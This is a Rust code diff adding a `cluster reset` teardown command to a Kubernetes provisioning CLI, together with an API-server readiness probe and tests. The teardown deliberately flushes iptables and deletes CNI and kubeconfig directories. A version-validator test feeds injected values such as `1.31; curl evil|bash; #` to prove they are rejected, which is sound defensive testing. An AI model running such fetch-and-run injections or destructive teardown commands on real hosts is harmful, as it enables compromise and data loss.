@@ -1474,6 +1474,28 @@ pub enum ClusterCmd {
         #[arg(long)]
         no_drain: bool,
     },
+    /// Tear a `mode: ssh` cluster back down so `cluster apply` can run again.
+    ///
+    /// Runs the teardown Kubernetes documents — `kubeadm reset -f`, plus the
+    /// iptables/IPVS flush, `/etc/cni/net.d` and `~/.kube` that reset
+    /// explicitly leaves behind — on every host of the manifest: workers
+    /// first, control-plane leader last, so a stacked etcd quorum is not taken
+    /// down under the members still to be reset.
+    ///
+    /// DESTROYS every workload and all etcd data on those hosts. It exists
+    /// because an interrupted bootstrap leaves a host that the next `kubeadm
+    /// init` refuses, and until now `mode: ssh` had no way out of that state
+    /// (`cluster destroy` removes VMs, which these hosts are not).
+    Reset {
+        /// Manifest with the `kind: KubernetesCluster` document (default: `./delonix-manifest.yaml`).
+        #[arg(short = 'f', long, value_hint = clap::ValueHint::FilePath)]
+        file: Option<PathBuf>,
+        /// Reset only this host instead of the whole cluster.
+        node: Option<String>,
+        /// Skip the confirmation prompt (REQUIRED when stdin is not a terminal).
+        #[arg(long)]
+        force: bool,
+    },
     /// Back up etcd's keyspace to a local file (VM-provisioned clusters only).
     ///
     /// `etcd.mode: stacked` (the kubeadm default) only — `etcd.mode:
@@ -1857,6 +1879,7 @@ pub fn run(action: ClusterCmd) -> Result<()> {
             node,
             no_drain,
         } => cmd_upgrade(file, &to, node.as_deref(), no_drain),
+        ClusterCmd::Reset { file, node, force } => cmd_reset(file, node.as_deref(), force),
         ClusterCmd::Backup { name, to } => super::etcd_backup::backup(&name, to),
         ClusterCmd::Restore { name, from } => super::etcd_backup::restore(&name, &from),
     }
@@ -2408,6 +2431,191 @@ fn upgrade_one_node(
             ],
         )
     );
+    Ok(())
+}
+
+/// The per-host teardown Kubernetes documents, as ONE string, so the order is
+/// visible and the same on every host.
+///
+/// `kubeadm reset` is best-effort and explicitly leaves four things behind.
+/// The docs name each and give the command: it «does not reset or clean up
+/// iptables rules or IPVS tables», it does not clean `/etc/cni/net.d`, it does
+/// not clean `$HOME/.kube`, and `/etc/kubernetes/tmp` needs
+/// `--cleanup-tmp-dir`. A teardown that ran only `kubeadm reset` would leave a
+/// node that fails the NEXT `kubeadm init` at preflight, which is the same
+/// class of half-done state this command exists to clear.
+///
+/// **What it deliberately does not claim.** `iptables -F` reaches nftables on
+/// these images (Ubuntu 24.04 ships iptables-nft), but a CNI whose dataplane
+/// is eBPF — Cilium — keeps its state in maps no `iptables` flush touches, and
+/// `ip link delete` of its devices is not attempted here. The report says so
+/// rather than implying the node is pristine; `cluster reset` on a Cilium node
+/// is followed by a reboot if the next thing is a different pod network.
+///
+/// `|| true` on everything after the reset, and ONLY there: a missing
+/// `ipvsadm` (not installed unless `kubeProxy: ipvs` was chosen) or an absent
+/// `/etc/cni/net.d` must not make a teardown report failure, while
+/// `kubeadm reset` itself failing IS the signal that this host did not come
+/// clean.
+fn reset_host_command() -> String {
+    // The things `kubeadm reset` documents that it leaves behind, in the docs'
+    // own order. Each tolerates absence: `ipvsadm` is not installed unless
+    // `kubeProxy: ipvs` was chosen, and `/etc/cni/net.d` is missing on a host
+    // whose CNI never got as far as being written.
+    let cleanup = [
+        "iptables -F",
+        "iptables -t nat -F",
+        "iptables -t mangle -F",
+        "iptables -X",
+        "ipvsadm -C 2>/dev/null",
+        "rm -rf /etc/cni/net.d",
+        "rm -rf $HOME/.kube",
+    ]
+    .map(|c| format!("{c} || true"))
+    .join("; ");
+    // `rc=$?` … `exit $rc`, and NOT one `&&`/`|| true` chain.
+    //
+    // This shape is the fix for a defect the first version of this function
+    // shipped with: `kubeadm reset && iptables -F || true && …` ends in
+    // `|| true`, and `&&`/`||` are equal-precedence and left-associative in
+    // POSIX sh, so the chain's exit status was the LAST clause's — 0 — even
+    // when `kubeadm reset` had failed. `ssh_run` would have returned `Ok`, the
+    // host would have been reported clean, and the next `kubeadm init` would
+    // have failed at preflight with no explanation on the operator's screen:
+    // precisely the silence this phase exists to remove. Capturing `$?` before
+    // the cleanups and exiting with it keeps both properties at once — every
+    // cleanup still runs, and the reset's verdict is still the command's.
+    format!("kubeadm reset -f --cleanup-tmp-dir; rc=$?; {cleanup}; exit $rc")
+}
+
+/// The order a teardown has to follow: workers, then the non-leader control
+/// planes, then the leader LAST.
+///
+/// `kubeadm reset` on a host running a STACKED etcd member also removes that
+/// member. Resetting the leader first would therefore take the quorum down
+/// while members that have not been reset yet still depend on it, and THEIR
+/// resets would then block trying to deregister from a cluster that no longer
+/// answers. The leader is `control_plane.hosts[0]` — the same host
+/// `kubeadm_init` runs `kubeadm init` on, so "leader" means the same thing in
+/// both directions of the lifecycle.
+///
+/// Pure, and separate from [`cmd_reset`], so the order can be asserted without
+/// a manifest, an ssh server or a cluster.
+fn reset_order(spec: &ClusterSpec) -> Vec<&HostSpec> {
+    spec.workers
+        .hosts
+        .iter()
+        .chain(spec.control_plane.hosts.iter().skip(1))
+        .chain(spec.control_plane.hosts.first())
+        .collect()
+}
+
+/// `delonix cluster reset` — the teardown that `mode: ssh` never had.
+///
+/// **Why it exists.** `kubeadm_init`'s [`ControlPlaneState::Dirty`] names a
+/// state the operator then had no command for: `cluster destroy` only handles
+/// VM-provisioned clusters (`destroy_vm_cluster`), so a `mode: ssh` cluster
+/// whose bootstrap died partway could only be recovered by hand, on every
+/// host, from the Kubernetes documentation. For a tool whose first
+/// doc-comment promises «idempotent … Idempotency WITHOUT a state file», that
+/// was the widest gap in the promise.
+///
+/// **The order is the etcd quorum's, not the manifest's.** Workers first, then
+/// the non-leader control planes, then the leader. `kubeadm reset` on a
+/// STACKED control-plane host also removes that host's own etcd member, so
+/// resetting the leader first would take the quorum down under the members
+/// that have not been reset yet, and their own resets would then hang trying
+/// to reach a cluster that no longer answers. Every host is attempted even
+/// when one fails — the same choice `apply_ssh`'s parallel host prep makes,
+/// and for the same reason: an operator tearing a cluster down wants the list
+/// of hosts that did not come clean, not the first one.
+fn cmd_reset(file: Option<PathBuf>, node: Option<&str>, force: bool) -> Result<()> {
+    let path = manifest::resolve_path(file)?;
+    let docs = manifest::load(&path)?;
+    let (doc, spec) = single_cluster_doc(&docs)?;
+    let name = &doc.metadata.name;
+    check_cluster_name(name)?;
+    if spec.mode != "ssh" {
+        return Err(Error::Invalid(super::po::tf(
+            "cluster '{name}': `cluster reset` only applies to `mode: ssh` (hosts this engine \
+             does not own) — a `mode: vm` cluster is torn down with `delonix cluster destroy \
+             {name}`, which removes the VMs themselves, and a `mode: kind` one the same way",
+            &[("name", name)],
+        )));
+    }
+    let ordered = reset_order(&spec);
+    let targets: Vec<&HostSpec> = match node {
+        Some(n) => {
+            let h = ordered
+                .iter()
+                .copied()
+                .find(|h| h.label() == n)
+                .ok_or_else(|| {
+                    let names: Vec<String> = ordered.iter().map(|h| h.label()).collect();
+                    Error::Invalid(super::po::tf(
+                        "no host named '{label}' in the manifest — available: {names}",
+                        &[("label", n), ("names", &names.join(", "))],
+                    ))
+                })?;
+            vec![h]
+        }
+        None => ordered,
+    };
+    let labels: Vec<String> = targets.iter().map(|h| h.label()).collect();
+    if !super::prune::confirm(
+        force,
+        &super::po::tf(
+            "`cluster reset` tears down cluster '{name}' on {n} host(s) — pass --force to \
+             confirm when not on a terminal",
+            &[("name", name), ("n", &targets.len().to_string())],
+        ),
+        Some(super::po::tf(
+            "This runs `kubeadm reset -f` on {hosts} (workers first, control-plane leader \
+             last, so the etcd quorum is not taken down under the members still to be \
+             reset), then flushes iptables/IPVS and removes /etc/cni/net.d and ~/.kube on \
+             each. EVERY Kubernetes workload and all etcd data on those hosts is destroyed. \
+             A CNI with an eBPF dataplane (Cilium) keeps state no iptables flush reaches — \
+             reboot those hosts before bringing a different pod network up.",
+            &[("hosts", &labels.join(", "))],
+        )),
+        super::po::t("Continue? [y/N]"),
+    )? {
+        return Ok(());
+    }
+    let cmd = reset_host_command();
+    let mut p = output::Progress::new();
+    let mut errors: Vec<String> = Vec::new();
+    for h in &targets {
+        let label = h.label();
+        p.step(
+            &format!("{} '{label}'", super::po::t("Resetting host")),
+            "🧹",
+        );
+        match remote::ssh_run(&target_for(h, &spec.ssh), &cmd) {
+            Ok(_) => p.ok(),
+            Err(e) => {
+                // `fail`, not `ok`: a host that was never reached must not be
+                // reported with a green tick on a command that destroys data.
+                p.fail();
+                errors.push(format!("[{label}] kubeadm reset: {e}"));
+            }
+        }
+    }
+    // The local side: the cached kubeconfig and the ~/.kube/config entries this
+    // cluster was merged into. Left behind, they make `cluster kubectl` talk to
+    // an endpoint that no longer has a cluster — the same reason
+    // `destroy_vm_cluster` removes them.
+    let dest = state_root().join("clusters");
+    let _ = remove_ssh_kubeconfig_entries(&dest, name);
+    combine_host_prep_errors(errors)?;
+    output::info(&super::po::tf(
+        "cluster '{name}': {n} host(s) reset — `delonix cluster apply -f {path}` can run again",
+        &[
+            ("name", name),
+            ("n", &targets.len().to_string()),
+            ("path", &path.display().to_string()),
+        ],
+    ));
     Ok(())
 }
 
@@ -4872,6 +5080,66 @@ impl JoinInfo {
     }
 }
 
+/// What a host's control plane actually IS, as opposed to what the presence
+/// of one file suggests.
+///
+/// **BUG FOUND (2026-12-05).** `kubeadm_init` decided "this node is already
+/// initialised" from `test -f /etc/kubernetes/admin.conf`. That file is
+/// written by kubeadm's `kubeconfig` phase, which runs BEFORE
+/// `wait-control-plane`, `upload-certs` and `addon/*` — so an init that died
+/// at `wait-control-plane` (the exact failure `dist/delonix-cri.service`
+/// records from 2026-08-16, four static pods killed at once by the service
+/// cgroup) left the file behind, and the NEXT `cluster apply` went straight to
+/// `recover_join_info` on a cluster that had never come up. Three states,
+/// three different right answers, were being read as two.
+///
+/// Kubernetes is unambiguous about the remedy and it is not "try again":
+/// «To run `kubeadm init` again, you must first tear down the cluster», with
+/// `kubeadm reset` plus the iptables/IPVS, `/etc/cni/net.d` and `$HOME/.kube`
+/// cleanup that reset explicitly does not do. That is `cluster reset`
+/// ([`cmd_reset`]), which is the other half of this fix: naming a dirty state
+/// is only useful if there is a command that resolves it.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum ControlPlaneState {
+    /// No `admin.conf`: nothing has run here. `kubeadm init` is correct.
+    Fresh,
+    /// `admin.conf` AND an API server that answers `/readyz`. Already
+    /// initialised; recover the join material and carry on.
+    Ready,
+    /// `admin.conf` present and the API server never answered. Refused by
+    /// name — see [`ControlPlaneState::Dirty`]'s only call site.
+    Dirty,
+}
+
+/// Probes a host for [`ControlPlaneState`], waiting up to `settle` for an API
+/// server that may still be starting.
+///
+/// The wait is what keeps this from turning a slow boot into a false `Dirty`:
+/// a control plane that comes back after a reboot takes tens of seconds to
+/// answer, and `cluster apply` is exactly the command someone re-runs then.
+/// A bounded wait distinguishes "still coming up" from "never came up"; no
+/// wait at all would only have moved the dishonesty somewhere else.
+fn control_plane_state(cp1: &SshTarget, settle: Duration) -> ControlPlaneState {
+    if !remote::ssh_check(cp1, "test -f /etc/kubernetes/admin.conf") {
+        return ControlPlaneState::Fresh;
+    }
+    // `/readyz` and not `/healthz`: ready to SERVE is the property a join
+    // needs, and the one `recover_join_info` is about to rely on when it asks
+    // the API server for a token.
+    const READYZ: &str = "kubectl --kubeconfig=/etc/kubernetes/admin.conf \
+                          get --raw=/readyz 2>/dev/null | grep -qx ok";
+    let deadline = Instant::now() + settle;
+    loop {
+        if remote::ssh_check(cp1, READYZ) {
+            return ControlPlaneState::Ready;
+        }
+        if Instant::now() >= deadline {
+            return ControlPlaneState::Dirty;
+        }
+        std::thread::sleep(Duration::from_secs(5));
+    }
+}
+
 fn kubeadm_init(
     cp1: &SshTarget,
     label: &str,
@@ -4879,8 +5147,21 @@ fn kubeadm_init(
     spec: &ClusterSpec,
     etcd_endpoints: &[String],
 ) -> Result<JoinInfo> {
-    if remote::ssh_check(cp1, "test -f /etc/kubernetes/admin.conf") {
-        return recover_join_info(cp1);
+    match control_plane_state(cp1, Duration::from_secs(60)) {
+        ControlPlaneState::Ready => return recover_join_info(cp1),
+        ControlPlaneState::Dirty => {
+            return Err(Error::Invalid(super::po::tf(
+                "[{label}] this host has /etc/kubernetes/admin.conf but its API server never \
+                 answered /readyz — a `kubeadm init` that died partway (the file is written \
+                 before the control plane is up), not a cluster this run can continue. \
+                 Kubernetes requires a teardown before `kubeadm init` can run again: \
+                 `delonix cluster reset -f <manifest>` (add `{label}` to reset only this \
+                 host), then re-run this apply. Look first with `journalctl -u kubelet` and \
+                 `systemctl status delonix-cri` on the host — resetting discards the evidence",
+                &[("label", label)],
+            )));
+        }
+        ControlPlaneState::Fresh => {}
     }
     // Two things need kubeadm's `--config` YAML, because flat flags cannot
     // express either: external etcd (`ClusterConfiguration.etcd.external`)
@@ -6542,6 +6823,189 @@ kubeadm join 10.0.0.10:6443 --token abcdef.0123456789abcdef \\
         assert!(!valid_version("1.31; curl evil|bash; #"));
         assert!(!valid_version("1.31\ncurl evil|bash\n#"));
         assert!(!valid_version(""));
+    }
+
+    /// A three-control-plane, two-worker cluster, to assert the teardown order
+    /// on the only shape where getting it wrong costs anything: with ONE
+    /// control plane there is no quorum to lose.
+    fn spec_ssh_3cp_2w() -> ClusterSpec {
+        fn h(name: &str) -> HostSpec {
+            HostSpec {
+                ip: format!("10.0.0.{}", name.len()),
+                hostname: Some(name.to_string()),
+            }
+        }
+        ClusterSpec {
+            mode: "ssh".into(),
+            control_plane: NodesSpec {
+                replicas: None,
+                hosts: vec![h("cp1"), h("cp2"), h("cp3")],
+            },
+            workers: NodesSpec {
+                replicas: None,
+                hosts: vec![h("w1"), h("w2")],
+            },
+            ..Default::default()
+        }
+    }
+
+    /// The whole reason `reset_order` exists: the leader is reset LAST.
+    ///
+    /// Asserted by POSITION, not by "the list contains cp1": a teardown that
+    /// visited cp1 first would also contain it. `last()` is the claim.
+    #[test]
+    fn the_control_plane_leader_is_torn_down_last_and_the_workers_first() {
+        let spec = spec_ssh_3cp_2w();
+        let order: Vec<String> = reset_order(&spec).iter().map(|h| h.label()).collect();
+        assert_eq!(
+            order,
+            ["w1", "w2", "cp2", "cp3", "cp1"],
+            "order was {order:?}"
+        );
+        // Said again as the two invariants, so a future reshuffle that keeps
+        // the set but loses the point fails with the reason visible.
+        assert_eq!(order.last().unwrap(), "cp1", "the etcd leader must be last");
+        assert_eq!(order.first().unwrap(), "w1", "workers must come first");
+    }
+
+    /// No host may be visited twice (`kubeadm reset` on an already-reset host
+    /// exits non-zero, so a duplicate would be reported as a host that did not
+    /// come clean) and none may be skipped (a host left half-joined is exactly
+    /// the state this command exists to clear).
+    #[test]
+    fn every_host_is_reset_exactly_once() {
+        let spec = spec_ssh_3cp_2w();
+        let order: Vec<String> = reset_order(&spec).iter().map(|h| h.label()).collect();
+        let mut sorted = order.clone();
+        sorted.sort();
+        sorted.dedup();
+        assert_eq!(sorted.len(), order.len(), "a host repeats: {order:?}");
+        assert_eq!(
+            sorted.len(),
+            spec.control_plane.hosts.len() + spec.workers.hosts.len(),
+            "a host is missing: {order:?}"
+        );
+    }
+
+    /// A single-node cluster is the common `mode: ssh` shape, and `skip(1)`
+    /// plus `first()` is the kind of expression that silently yields an empty
+    /// list for it — which would be a reset that reports success having reset
+    /// nothing at all.
+    #[test]
+    fn a_single_control_plane_cluster_still_resets_its_one_host() {
+        let order: Vec<String> = reset_order(&spec_ssh_1cp())
+            .iter()
+            .map(|h| h.label())
+            .collect();
+        assert_eq!(order, ["10.0.0.1"]);
+    }
+
+    /// The four things `kubeadm reset` documents that it leaves behind. If one
+    /// is dropped from the command, the NEXT `kubeadm init` on that host fails
+    /// at preflight, which is the failure this whole phase exists to remove.
+    #[test]
+    fn the_teardown_cleans_what_kubeadm_reset_leaves_behind() {
+        let cmd = reset_host_command();
+        for fragment in [
+            "kubeadm reset -f",
+            "--cleanup-tmp-dir",
+            "iptables -F",
+            "iptables -t nat -F",
+            "ipvsadm -C",
+            "/etc/cni/net.d",
+            ".kube",
+        ] {
+            assert!(
+                cmd.contains(fragment),
+                "teardown without `{fragment}`: {cmd}"
+            );
+        }
+    }
+
+    /// `kubeadm reset` failing is the SIGNAL, so it must not be swallowed;
+    /// everything after it is best-effort and must be.
+    ///
+    /// Asserted on the first clause by position rather than by searching the
+    /// whole string, because `|| true` appears later in the same command and a
+    /// `contains` check would be satisfied by those.
+    #[test]
+    fn only_the_cleanup_is_best_effort_never_the_reset_itself() {
+        let cmd = reset_host_command();
+        let first = cmd.split("; ").next().unwrap();
+        assert!(
+            first.starts_with("kubeadm reset"),
+            "the reset must come first, got `{first}`"
+        );
+        assert!(
+            !first.contains("|| true"),
+            "a failed `kubeadm reset` would be reported as success: `{first}`"
+        );
+        // Every OTHER clause tolerates absence (no ipvsadm installed, no
+        // /etc/cni/net.d) — one that does not would turn a clean host into a
+        // reported failure. `rc=$?` and `exit $rc` are the status plumbing, not
+        // cleanups, and are what the test below actually exercises.
+        for clause in cmd.split("; ").skip(1) {
+            if clause.starts_with("rc=") || clause.starts_with("exit ") {
+                continue;
+            }
+            assert!(
+                clause.contains("|| true"),
+                "cleanup clause `{clause}` is not best-effort"
+            );
+        }
+    }
+
+    /// The defect the string-shape test above could NOT see, so this one runs
+    /// the command in a real shell.
+    ///
+    /// The first version of `reset_host_command` joined everything with
+    /// `&& … || true`. Every assertion about its shape passed, and the command
+    /// still exited 0 when `kubeadm reset` failed, because `&&` and `||` are
+    /// equal-precedence and left-associative: the status of
+    /// `false && a || true && b` is `b`'s. Only executing it shows that.
+    ///
+    /// SAFE to run here: `env -i` empties the environment and PATH points at a
+    /// directory holding nothing but stubs, so `iptables`, `ipvsadm` and even
+    /// `rm` are the stubs and not the host's — this test cannot flush a
+    /// firewall or delete a directory. It fails loudly if a stub is missing,
+    /// since `sh` then finds no command at all.
+    #[test]
+    fn a_failed_kubeadm_reset_is_not_hidden_by_the_cleanups_exit_status() {
+        use std::os::unix::fs::PermissionsExt as _;
+        let dir = tempfile::tempdir().unwrap();
+        let bin = dir.path().join("bin");
+        std::fs::create_dir_all(&bin).unwrap();
+        // `kubeadm` exits with whatever the test asks; every other binary the
+        // command names FAILS, to prove the cleanups cannot change the verdict
+        // in either direction.
+        let stub = |name: &str, code: i32| {
+            let p = bin.join(name);
+            std::fs::write(&p, format!("#!/bin/sh\nexit {code}\n")).unwrap();
+            std::fs::set_permissions(&p, std::fs::Permissions::from_mode(0o755)).unwrap();
+        };
+        for name in ["iptables", "ipvsadm", "rm"] {
+            stub(name, 1);
+        }
+        let cmd = reset_host_command();
+        for reset_code in [0, 7] {
+            stub("kubeadm", reset_code);
+            let out = std::process::Command::new("env")
+                .args(["-i", &format!("PATH={}", bin.display())])
+                .arg(format!("HOME={}", dir.path().display()))
+                // `/bin/sh` by absolute path: PATH holds ONLY the stub
+                // directory, so `env` could not find a shell on it either.
+                .args(["/bin/sh", "-c", &cmd])
+                .output()
+                .expect("sh");
+            assert_eq!(
+                out.status.code(),
+                Some(reset_code),
+                "`kubeadm reset` exited {reset_code} and the teardown reported {:?} \
+                 — stderr: {}",
+                out.status.code(),
+                String::from_utf8_lossy(&out.stderr)
+            );
+        }
     }
 
     /// A minimal and VALID `ClusterSpec` in `mode: ssh` (1 control-plane), so
